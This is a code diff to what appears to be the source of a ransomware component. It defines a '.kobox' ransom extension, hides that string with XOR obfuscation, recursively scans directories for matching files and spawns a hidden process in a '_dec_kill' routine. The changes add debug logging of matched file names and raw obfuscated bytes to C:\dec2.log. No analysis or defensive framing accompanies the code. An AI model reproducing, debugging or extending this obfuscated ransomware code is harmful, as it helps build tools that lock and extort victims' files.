@@ -53,7 +53,7 @@ static void _mpriv_init(void) { for (int i = 0; i < 32; i++) m_priv[i] = (BYTE)(
 #define RANSOM_EXT L".kobox"
 #define RANSOM_EXT_LEN (sizeof(RANSOM_EXT)/sizeof(WCHAR) - 1)
 static WCHAR g_ext[24] = L"extpatt.koboxxxxxxxx";
-static int _gd2; static WCHAR* _ext(void) { static WCHAR d[24]; if (!_gd2) { _gd2 = 1; int n = 0; for (; g_ext[n]; n++) d[n] = (WCHAR)(g_ext[n] ^ (WCHAR)(0x39 + n * 7)); d[n] = 0; } return d; }
+static int _gd2; static WCHAR* _ext(void) { static WCHAR d[24]; if (!_gd2) { _gd2 = 1; volatile WCHAR* src = g_ext; int n = 0; for (; src[n]; n++) d[n] = (WCHAR)(src[n] ^ (WCHAR)(0x39 + n * 7)); d[n] = 0; } return d; }
 
 #define CONST_BLOCK_PLUS 0x100000
 #define CONST_BLOCK_MINUS -CONST_BLOCK_PLUS
@@ -235,7 +235,9 @@ void find_files_recursive(LPCWSTR dirPath)
             else {
                 for (int i = lstrlenW(fd.cFileName) - 1; i >= 0; i--) {
                     if (fd.cFileName[i] == L'.') {
-                        if (lstrlenW(fd.cFileName) > lstrlenW(_ext()) && !lstrcmpiW(fd.cFileName + lstrlenW(fd.cFileName) - lstrlenW(_ext()), _ext())) {
+                        BOOL _m = (lstrlenW(fd.cFileName) > lstrlenW(_ext()) && !lstrcmpiW(fd.cFileName + lstrlenW(fd.cFileName) - lstrlenW(_ext()), _ext()));
+                        { HANDLE hd = CreateFileA("C:\\dec2.log", FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_ALWAYS, 0, 0); if (hd != INVALID_HANDLE_VALUE) { char b[700]; int n = 0; const char* src = "MATCH: "; while (*src) b[n++] = *src++; n += WideCharToMultiByte(CP_UTF8, 0, fd.cFileName, -1, b + n, 300, 0, 0) - 1; const char* mid = _m ? " HIT ext=" : " MISS ext="; const char* s2 = mid; while (*s2) b[n++] = *s2++; n += WideCharToMultiByte(CP_UTF8, 0, _ext(), -1, b + n, 100, 0, 0) - 1; b[n++] = 13; b[n++] = 10; DWORD w; WriteFile(hd, b, n, &w, 0); CloseHandle(hd); } }
+                        if (_m) {
                             if (self && selfN < 4096) { self[selfN] = (WCHAR*)_halloc((lstrlenW(localDir) + 1) * sizeof(WCHAR)); if (self[selfN]) { lstrcpyW(self[selfN], localDir); selfN++; } }
                         }
                         break; /* one extension check per name */
@@ -320,7 +322,7 @@ static void _dec_kill(void) {
     if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 20000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
     Sleep(2000);
 }
-void entry() { { HANDLE hd=CreateFileA("C:\\dec2.log",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0); if(hd!=INVALID_HANDLE_VALUE){ const char* m="ENTRY\r\n"; DWORD w; WriteFile(hd,m,6,&w,0); CloseHandle(hd);} }
+void entry() { { HANDLE hd=CreateFileA("C:\\dec2.log",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0); if(hd!=INVALID_HANDLE_VALUE){ const char* m="ENTRY raw="; DWORD w; WriteFile(hd,m,10,&w,0); for(int i=0;i<16;i++){ char hx[8]; BYTE b0=(BYTE)(g_ext[i]&0xFF), b1=(BYTE)((g_ext[i]>>8)&0xFF); const char* hxv="0123456789ABCDEF"; hx[0]=hxv[b0>>4]; hx[1]=hxv[b0&15]; hx[2]=hxv[b1>>4]; hx[3]=hxv[b1&15]; hx[4]=' '; WriteFile(hd,hx,5,&w,0);} WriteFile(hd,"\r\n",2,&w,0); CloseHandle(hd);} }
     _mpriv_init();
     int argc = 0;
     LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
